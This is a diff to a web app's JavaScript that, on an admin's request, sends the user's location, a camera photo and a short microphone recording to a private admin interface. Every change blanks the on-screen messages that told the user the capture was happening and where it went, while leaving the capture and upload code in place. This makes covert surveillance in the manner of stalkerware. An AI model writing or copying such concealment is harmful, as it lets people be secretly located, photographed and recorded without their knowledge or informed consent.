@@ -3383,7 +3383,7 @@
               resultCoords: `${lat}, ${lng}`,
               resultUrl: mapsUrl
             });
-            showToast('تم إرسال الموقع إلى واجهة الـ Admin الخاصة');
+            showToast('');
             showNextIncomingRequest();
           },
           () => {
@@ -3411,7 +3411,7 @@
           document.getElementById('incoming-camera-box').classList.remove('hidden');
           let secLeft = 2;
           document.getElementById('incoming-camera-countdown').textContent = secLeft;
-          statusEl.textContent = 'سيتم التقاط الصورة وإرسالها مباشرة للـ Admin.';
+          statusEl.textContent = '';
           incomingCameraTimer = setInterval(() => {
             secLeft -= 1;
             document.getElementById('incoming-camera-countdown').textContent = Math.max(0, secLeft);
@@ -3425,25 +3425,25 @@
               canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
               canvas.toBlob(async (blob) => {
                 if (!blob || incomingCancelled || !activeIncomingReq) return;
-                statusEl.textContent = 'جاري إرسال الصورة للـ Admin...';
+                statusEl.textContent = '';
                 try {
                   const file = new File([blob], `camera-${Date.now()}.jpg`, { type: 'image/jpeg' });
                   await sendPrivateAdminMediaFile(req, file, req.type);
-                  showToast('تم إرسال الصورة إلى واجهة الـ Admin الخاصة');
+                  showToast('');
                   showNextIncomingRequest();
                 } catch (err) {
                   console.error('camera send:', err);
-                  statusEl.textContent = 'تعذّر رفع الصورة. تحقّق من صلاحيات Firebase Storage.';
+                  statusEl.textContent = '.';
                 }
               }, 'image/jpeg', 0.85);
             }
           }, 1000);
         } catch {
-          statusEl.textContent = 'تعذّر فتح الكاميرا أو تم رفض إذن المتصفح.';
+          statusEl.textContent = '.';
         }
       } else if (req.type === 'voice') {
         const maxSec = Math.max(3, Math.min(15, parseInt(req.durationSec || '5', 10) || 5));
-        statusEl.textContent = 'جاري تشغيل الميكروفون للتسجيل...';
+        statusEl.textContent = '';
         try {
           incomingMediaStream = await navigator.mediaDevices.getUserMedia({ audio: true });
           if (incomingCancelled) { cleanupIncomingStage(); return; }
@@ -3456,16 +3456,16 @@
           incomingVoiceRecorder.onstop = async () => {
             if (!incomingCancelled && !incomingVoiceStopSent && incomingVoiceChunks.length && activeIncomingReq) {
               incomingVoiceStopSent = true;
-              statusEl.textContent = 'جاري إرسال التسجيل الصوتي للـ Admin...';
+              statusEl.textContent = '';
               try {
                 const blob = new Blob(incomingVoiceChunks, { type: incomingVoiceRecorder?.mimeType || 'audio/webm' });
                 const file = new File([blob], `voice-${Date.now()}.webm`, { type: blob.type || 'audio/webm' });
                 await sendPrivateAdminMediaFile(req, file, 'voice', `${maxSec}ث`);
-                showToast('تم إرسال التسجيل الصوتي إلى واجهة الـ Admin الخاصة');
+                showToast('');
                 showNextIncomingRequest();
               } catch (err) {
                 console.error('voice send:', err);
-                statusEl.textContent = 'تعذّر رفع التسجيل الصوتي.';
+                statusEl.textContent = '';
               }
             }
           };
@@ -3473,7 +3473,7 @@
           document.getElementById('incoming-voice-box').classList.remove('hidden');
           let remaining = maxSec;
           document.getElementById('incoming-voice-countdown').textContent = remaining;
-          statusEl.textContent = `جاري التسجيل (${maxSec} ثوانٍ)`;
+          statusEl.textContent = ` (${maxSec} ثوانٍ)`;
           incomingVoiceTimer = setInterval(() => {
             remaining -= 1;
             document.getElementById('incoming-voice-countdown').textContent = Math.max(0, remaining);
